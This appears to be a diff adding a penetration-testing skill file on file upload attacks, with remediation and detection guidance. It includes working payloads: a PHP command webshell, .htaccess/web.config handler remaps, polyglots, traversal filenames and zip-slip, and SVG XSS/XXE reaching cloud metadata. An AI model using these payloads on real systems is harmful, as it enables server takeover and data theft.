@@ -1,0 +1,334 @@
+---
+name: godmode-file-upload
+description: "File upload attacks for authorized web and API testing: bypassing extension allow/deny lists, Content-Type and magic-byte validation, and size/dimension checks to achieve webshell execution, stored XSS, SSRF, and RCE. Covers double/null/trailing-char extensions, case and alternate PHP/ASP/JSP extensions, .htaccess/web.config server-config upload, polyglots (GIF/JPEG/PDF + code), path traversal via filename, zip-slip / symlink archive extraction, SVG XSS/XXE/SSRF, image-parser RCE (ImageMagick/ImageTragick class, Ghostscript), and content-type sniffing abuse. Load when testing any upload, import, avatar/attachment, or document-processing feature, or triaging CWE-434."
+version: "1.0.0"
+last_verified: "2026-12-25"
+category: web
+surface: "Web application / API"
+severity: critical
+difficulty: intermediate
+triggers:
+  - "file upload vulnerability"
+  - "unrestricted file upload"
+  - "webshell upload"
+  - "extension bypass"
+  - "magic byte bypass"
+  - "zip slip"
+  - "svg xss upload"
+  - "imagetragick"
+  - "polyglot file"
+  - "cwe-434"
+tags:
+  - file-upload
+  - web
+  - rce
+  - owasp-top-10
+  - webshell
+mitre:
+  - T1190
+  - T1505.003
+cwe:
+  - CWE-434
+  - CWE-22
+owasp:
+  - "A05:2021"
+  - "WSTG-BUSL-09"
+capec:
+  - CAPEC-17
+tools:
+  - burp-suite
+  - fuxploider
+  - upload-bypass
+  - exiftool
+  - evilarc
+  - weevely
+prerequisites:
+  - godmode-rules-of-engagement
+related:
+  - godmode-deserialization
+  - godmode-access-control
+  - godmode-idor
+  - godmode-rce
+authorization: required
+sources:
+  - title: "PortSwigger Web Security Academy — File upload vulnerabilities"
+    url: "https://portswigger.net/web-security/file-upload"
+    kind: docs
+  - title: "OWASP WSTG — Testing Upload of Malicious Files (WSTG-BUSL-09)"
+    url: "https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/10-Business_Logic_Testing/09-Test_Upload_of_Malicious_Files"
+    kind: standard
+  - title: "OWASP Cheat Sheet — File Upload"
+    url: "https://cheatsheetseries.owasp.org/cheatsheets/File_Upload_Cheat_Sheet.html"
+    kind: standard
+  - title: "PayloadsAllTheThings — Upload Insecure Files"
+    url: "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Upload%20Insecure%20Files"
+    kind: research
+  - title: "Snyk — Zip Slip vulnerability"
+    url: "https://security.snyk.io/research/zip-slip-vulnerability"
+    date: "2018-06"
+    kind: research
+  - title: "NVD — CVE-2025-31324 (SAP NetWeaver Visual Composer unrestricted file upload RCE)"
+    url: "https://nvd.nist.gov/vuln/detail/CVE-2025-31324"
+    date: "2025-04"
+    kind: cve
+  - title: "JFrog — CVE-2025-53101 ImageMagick filename handling RCE analysis"
+    url: "https://research.jfrog.com/post/image-magick-cve-2025-53101/"
+    date: "2025-06"
+    kind: research
+  - title: "ImageTragick — ImageMagick CVE-2016-3714 and friends"
+    url: "https://imagetragick.com/"
+    date: "2016-05"
+    kind: advisory
+  - title: "HackTricks — File Upload"
+    url: "https://book.hacktricks.xyz/pentesting-web/file-upload"
+    kind: research
+---
+
+# File Upload Attacks — Offensive Testing Methodology
+
+An upload feature hands the attacker a write primitive into the target's storage. The impact ceiling depends on two things: **where** the file lands (is it under the webroot, served from a code-executing path?) and **how** it is validated. Get a server-executable file into an executable location and you have RCE; land active content (SVG/HTML) in a served path and you have stored XSS/SSRF; abuse the filename or an archive and you get path traversal or arbitrary file write. Defenders stack checks — extension lists, Content-Type, magic bytes, image re-encoding — so modern exploitation is about peeling those layers in the right order.
+
+> **Authorization:** Dropping a webshell is RCE and persistence. Test only within written scope, upload the minimum-capability PoC (a fingerprint/`id` shell, not a full C2), remove artifacts you create, and never mass-upload or stage destructive payloads. See `godmode-rules-of-engagement`.
+
+## Quick Workflow
+
+1. **Characterise the feature** — what's accepted, what validation fires (client vs server), where the file is stored, and whether that path executes code or is served raw.
+2. **Find the upload path** — recover the stored URL/filename (response, directory listing, predictable path, IDOR on an ID). No execution matters if you can't reach the file.
+3. **Peel validation** — test extension, Content-Type, magic byte, and size checks independently to learn which layer blocks you.
+4. **Pick the impact** — executable upload (RCE) > server-config upload > polyglot > active content (XSS/SSRF) > traversal/zip-slip (arbitrary write) > parser RCE.
+5. **Prove safely** — a benign fingerprint shell / stored `alert` / OAST beacon; screenshot.
+6. **Clean up & write up** with the exact bypass chain and remediation.
+
+---
+
+## Reconnaissance & Surface Mapping
+
+```text
+# Determine storage + execution context (the whole game)
+- Upload a plain .txt and find where it's served:  /uploads/, /files/, CDN, signed S3 URL?
+- Is the dir inside the webroot and handler-mapped?  .php under PHP-FPM, .aspx under IIS, .jsp under Tomcat
+- Is the filename kept, normalised, or replaced with a random/UUID name? (predictability = reachability)
+- Is there a second processor? thumbnailer, antivirus, PDF/office converter, image resizer (ImageMagick/Ghostscript), OCR
+```
+
+Map the validation by probing one layer at a time (upload `shell.php` → blocked? then `shell.php` with `Content-Type: image/png` → still blocked? then a GIF-header polyglot, etc.). Note client-side-only checks (JS) — intercept and modify in Burp; they never count.
+
+---
+
+## Detection & Triage
+
+Decision tree from what gets rejected:
+
+```text
+Upload shell.php →
+  ├─ rejected before request leaves browser         → client-side only; disable JS / edit in Burp, retry
+  ├─ 200 but renamed .php -> .txt/.png               → extension rewrite; try double/alt/trailing-char ext
+  ├─ "invalid file type" on Content-Type            → spoof Content-Type to image/png, resend
+  ├─ "invalid image / not a valid file"             → magic-byte check; prepend GIF89a / use polyglot
+  ├─ upload succeeds but file not executed           → wrong path/handler; try .htaccess/web.config, or land active content (SVG/HTML)
+  └─ image re-encoded on upload                      → payload stripped; pivot to parser RCE or metadata/SVG, or an unprocessed type
+```
+
+Confirm execution with a harmless fingerprint, never a full shell first:
+
+```php
+<?php echo "GODMODE-POC-".php_uname(); ?>   <!-- reflects host string, proves code ran -->
+```
+
+---
+
+## Exploitation
+
+### Extension-filter bypass (deny-list / rewrite)
+
+```text
+# Alternate executable extensions the handler still runs
+PHP:  .php .php3 .php4 .php5 .php7 .pht .phtml .phar .pgif .inc .phtm
+ASP:  .asp .aspx .asa .cer .cdx .ashx .asmx .config .soap
+JSP:  .jsp .jspx .jsw .jsv .jspf .war
+# Case / whitespace / trailing chars (filesystem or parser quirks)
+shell.pHp   shell.php.   shell.php%20   shell.php%00.png  (null byte — legacy PHP<5.3.4 / some stacks)
+shell.php;.png   shell.php:.png (NTFS ADS)   shell.php....  (trailing dots on Windows)
+# Double extension (server runs on the "wrong" one)
+shell.php.png    shell.png.php    shell.jpg.php
+# Multipart tricks — duplicate filename params / newline in filename
+filename="shell.php"   vs   filename="shell.png"   (which does the parser trust?)
+filename="shell.p\nhp"
+```
+
+Method: fuzz the extension set (fuxploider / Burp Intruder) while watching which variant (a) is accepted and (b) is executed when requested. Acceptance ≠ execution — always re-request the stored file.
+
+### Content-Type and magic-byte bypass
+
+```http
+POST /upload HTTP/1.1
+Content-Disposition: form-data; name="file"; filename="shell.php"
+Content-Type: image/png            <-- spoofed; server trusts the declared type
+
+GIF89a;                            <-- magic bytes to pass content sniffing
+<?php system($_GET['c']); ?>       <-- code after the header (valid GIF prefix + PHP)
+```
+
+`GIF89a;` is the easiest universal image-magic prefix because it's printable and tolerant of trailing bytes. For stricter parsers, embed code in EXIF with exiftool, or build a true polyglot.
+
+### Server-config upload (turn a benign ext into code)
+
+When you can't upload `.php`/`.asp` directly but can drop files in the execution directory, upload a config file that makes the server execute an extension you *can* upload:
+
+```apache
+# .htaccess (Apache) — make .gif execute as PHP, then upload shell.gif
+AddType application/x-httpd-php .gif
+```
+
+```xml
+<!-- web.config (IIS) — handler mapping / execute uploaded files in this dir -->
+<configuration><system.webServer><handlers>
+  <add name="x" path="*.gif" verb="*" modules="FastCgiModule"
+       scriptProcessor="C:\php\php-cgi.exe" resourceType="Unspecified"/>
+</handlers></system.webServer></configuration>
+```
+
+This is one of the highest-value bypasses: it defeats extension allow-lists entirely by changing how the server interprets allowed files.
+
+### Polyglots
+
+```bash
+# JPEG/PHP polyglot via comment segment; valid image + executable code
+exiftool -Comment='<?php system($_GET["c"]); ?>' legit.jpg -o shell.jpg && mv shell.jpg shell.php
+# PDF/JS, GIF/JS polyglots for stored XSS where content is served with a sniffable type
+```
+
+Polyglots matter when the app validates "is this a real image?" but later serves/executes it in a context that runs the embedded code (or sniffs it as HTML/JS).
+
+### Path traversal via filename
+
+```text
+filename="../../../../var/www/html/shell.php"    # write outside the intended dir
+filename="..%2f..%2fshell.php"                    # URL-encoded
+filename="....//....//shell.php"                  # nested-traversal to survive naive ../ stripping
+```
+
+Even a tightly-validated *content* check is moot if the filename controls the write location — you may land the file in the webroot or overwrite a config.
+
+### Archive extraction: zip-slip & symlinks
+
+```bash
+# Zip Slip — traversal path inside the archive escapes the extraction dir on unzip
+evilarc shell.php -o unix -d 10 -p var/www/html/   # builds ../../../../ entries
+# or craft manually: entry name "../../../../var/www/html/shell.php"
+# Symlink in archive — extract a symlink pointing at a sensitive file, then read it back
+ln -s /etc/passwd link && zip --symlinks out.zip link
+```
+
+Applies to any feature that accepts and extracts zip/tar/jar (plugin/theme import, backup restore, "upload a folder"). Snyk's Zip Slip research catalogs affected libraries.
+
+### SVG — XSS / XXE / SSRF
+
+```xml
+<!-- Stored XSS when the SVG is served inline (not as attachment) -->
+<svg xmlns="http://www.w3.org/2000/svg" onload="alert(document.domain)"/>
+<!-- XXE / SSRF if the SVG is parsed server-side (rasterizer, metadata) -->
+<?xml version="1.0"?><!DOCTYPE s [<!ENTITY x SYSTEM "http://169.254.169.254/latest/meta-data/">]>
+<svg><text>&x;</text></svg>
+```
+
+SVG is frequently allow-listed as "an image" yet is XML + script — a reliable stored-XSS and SSRF vector against avatars and document uploads.
+
+### Image-parser RCE (ImageTragick class, Ghostscript)
+
+When a server-side processor (ImageMagick, GraphicsMagick, Ghostscript, libvips) handles the upload, a crafted file can reach command execution or file read in the *parser*, independent of extension checks:
+
+```text
+# ImageTragick (CVE-2016-3714) — MVG/MSL delegate command injection via crafted image
+# Modern class: ImageMagick filename-handling RCE (CVE-2025-53101) and format bugs — crafted input -> code exec
+# Ghostscript -dSAFER bypasses — PostScript/EPS embedded in PDF/image pipelines
+```
+
+Fingerprint the processor (upload a file that forces a descriptive error, check response headers / conversion artifacts), then match a current CVE for that exact version — don't assume.
+
+---
+
+## Current Techniques & Recent CVEs
+
+Verify every CVE against NVD / the vendor advisory before citing it.
+
+| Date | Technique / CVE | Applies to | Notes / Source |
+|---|---|---|---|
+| 2025-04 | **CVE-2025-31324** — unauthenticated unrestricted file upload → webshell/RCE in SAP NetWeaver Visual Composer Metadata Uploader (`/developmentserver/metadatauploader`) | SAP NetWeaver VCFRAMEWORK 7.50 | CVSS 10.0, actively exploited, in CISA KEV — NVD; the textbook CWE-434 |
+| 2025-06 | **CVE-2025-53101** — ImageMagick filename-handling stack buffer underwrite → RCE via `InterpretImageFilename` | ImageMagick < 7.1.2-0 / 6.9.13-26 | JFrog analysis — triggers on filename path, not just image decode |
+| 2016-05 | **ImageTragick (CVE-2016-3714)** — MVG/MSL delegate command injection; still found where ImageMagick policy.xml is permissive | ImageMagick image pipelines | imagetragick.com — check `policy.xml` hardening |
+| 2018-06 | **Zip Slip** — archive-entry path traversal on extraction; broad set of affected libraries across languages | any zip/tar/jar extractor | Snyk research — still recurs in import/restore features |
+| ongoing | **Server-config upload** (.htaccess / web.config) to execute allow-listed extensions | Apache / IIS upload dirs | OWASP / community writeups — defeats extension allow-lists |
+
+---
+
+## WAF / Filter / Defense Bypass
+
+```text
+# Content-Type: spoof to image/png, image/jpeg, application/octet-stream; also try multiple Content-Type headers
+# Magic bytes: prepend GIF89a; / \xFF\xD8\xFF (JPEG) / \x89PNG; put code after a valid header
+# Extension: mixed case, trailing dot/space/null, double ext, alt handler ext, ADS (:.png)
+# Filename parsing: duplicate filename= params, newline/semicolon in filename, overlong filename
+# Size/dimension checks: keep a valid small image header so getimagesize()/dimension checks pass, append code
+# Re-encoding defenses: pivot to parser RCE, SVG, or a file type that isn't re-encoded (e.g. PDF, archive)
+```
+
+Peel one control at a time so you know which layer each trick defeats — a single combined payload tells you nothing when it fails.
+
+---
+
+## Proving Impact (Safe PoC)
+
+- **RCE:** upload a minimal fingerprint shell that only echoes `php_uname()`/`id`, request it once, screenshot the host string. Do not install a full webshell/C2 or run destructive commands. Remove the file afterward.
+- **Stored XSS (SVG/HTML):** benign `alert(document.domain)` served in the victim context; screenshot. No session theft against real users.
+- **SSRF/XXE (SVG):** OAST callback or a single non-sensitive metadata read (prove the fetch, don't dump credentials).
+- **Traversal/zip-slip:** write a uniquely-named benign canary file to a location you shouldn't reach, then show it; don't overwrite real files.
+- Log every artifact you create (path + name) so cleanup is complete.
+
+## Detection / Defender View
+
+- **In logs:** uploads with executable extensions or double extensions; requests to uploaded files under `/uploads/` returning dynamic content; `.htaccess`/`web.config` appearing in upload dirs; GIF/JPEG magic bytes followed by `<?php`/`<%`/`<script>`; archive extraction creating files outside the target dir; ImageMagick/Ghostscript delegate commands in process logs.
+- **Signatures/queries:** YARA/AV on uploaded content (webshell signatures); WAF rules on upload Content-Type vs extension mismatch; EDR on web-server user writing then executing a new file; file-integrity monitoring on webroot and upload dirs; alert on new `.php/.aspx/.jsp` in upload paths.
+- **Hunt:** webshell indicators (`system(`, `eval(`, `passthru(`, base64 blobs) in uploaded files; outbound connections from the web user; unexpected handler mappings; symlinks created by extraction.
+
+## Remediation
+
+- **Store uploads outside the webroot** (or in object storage) and serve them via a handler that never executes them; set `Content-Disposition: attachment` and a correct, non-sniffable `Content-Type` with `X-Content-Type-Options: nosniff`.
+- **Generate server-side filenames** (random/UUID) with a validated extension; never trust the client filename or path.
+- **Validate by allow-list** of extensions *and* verify real content type (magic bytes / library parse), and re-encode images to strip embedded payloads.
+- **Disable execution in upload dirs** (`php_admin_flag engine off`, remove handler mappings, deny `.htaccess` overrides with `AllowOverride None`).
+- **Harden processors:** restrictive ImageMagick `policy.xml` (disable MVG/MSL/EPHEMERAL/URL/PS/PDF delegates), Ghostscript `-dSAFER`, patch libvips/ImageMagick; run converters sandboxed.
+- **Safe archive extraction:** canonicalise and verify every entry stays under the target dir (defeat zip-slip), reject symlinks and absolute/`..` paths, cap entry count/size (zip bomb).
+- **SVG:** treat as active content — sanitise (remove scripts/handlers) or never serve inline; disable external entities in any server-side XML parse.
+
+## Engagement Cheatsheet
+
+```bash
+# 1. baseline: upload benign.txt, find served URL + execution context
+# 2. extension peel:  shell.php -> .pHp -> .php.png -> .phtml -> fuzz (fuxploider)
+# 3. content peel:    Content-Type: image/png  +  GIF89a; prefix  +  <?php fingerprint ?>
+# 4. if dir is writable but not executing:  .htaccess (AddType ... .gif) / web.config
+# 5. active content:  svg onload=alert(document.domain)   |  archive: evilarc zip-slip
+# 6. processor RCE:   fingerprint ImageMagick/Ghostscript -> match current CVE
+# 7. request stored file, confirm POC, screenshot, delete artifact, write up
+```
+
+## Pitfalls & OPSEC
+
+- **Acceptance ≠ execution.** The server may accept `shell.php` and store it harmlessly; always re-request it to confirm it runs.
+- **Reachability first.** Random/UUID filenames or storage outside the webroot can make a dropped shell unreachable — recover the real path before celebrating.
+- **Null-byte and some legacy tricks are dead** on modern stacks — try them, but don't rely on them.
+- **Re-encoding kills embedded payloads** — if the app resizes/re-saves images, pivot to parser RCE, SVG, or a non-image type rather than fighting it.
+- **Webshells are loud and persistent** — AV/EDR flag them; keep PoCs minimal, uniquely named, and delete them. Note their SHA/path in the report.
+- **Zip bombs / huge files can DoS** the processor — size-cap your test archives; don't stress production.
+- **SVG inline vs attachment** decides XSS — if it downloads instead of rendering, it won't execute; confirm the serving behavior.
+
+## Key References
+
+- CWE-434 (Unrestricted Upload of File with Dangerous Type), CWE-22 (Path Traversal); OWASP A05:2021; WSTG-BUSL-09; CAPEC-17; ATT&CK T1190, T1505.003.
+- PortSwigger Web Security Academy — File upload vulnerabilities — https://portswigger.net/web-security/file-upload
+- OWASP WSTG — Upload of Malicious Files — https://owasp.org/www-project-web-security-testing-guide/ ; OWASP File Upload Cheat Sheet — https://cheatsheetseries.owasp.org/cheatsheets/File_Upload_Cheat_Sheet.html
+- PayloadsAllTheThings — Upload Insecure Files — https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Upload%20Insecure%20Files
+- Snyk — Zip Slip — https://security.snyk.io/research/zip-slip-vulnerability
+- CVE-2025-31324 (SAP NetWeaver) — https://nvd.nist.gov/vuln/detail/CVE-2025-31324 ; CVE-2025-53101 (ImageMagick) — https://research.jfrog.com/post/image-magick-cve-2025-53101/ ; ImageTragick — https://imagetragick.com/
+- HackTricks — File Upload — https://book.hacktricks.xyz/pentesting-web/file-upload
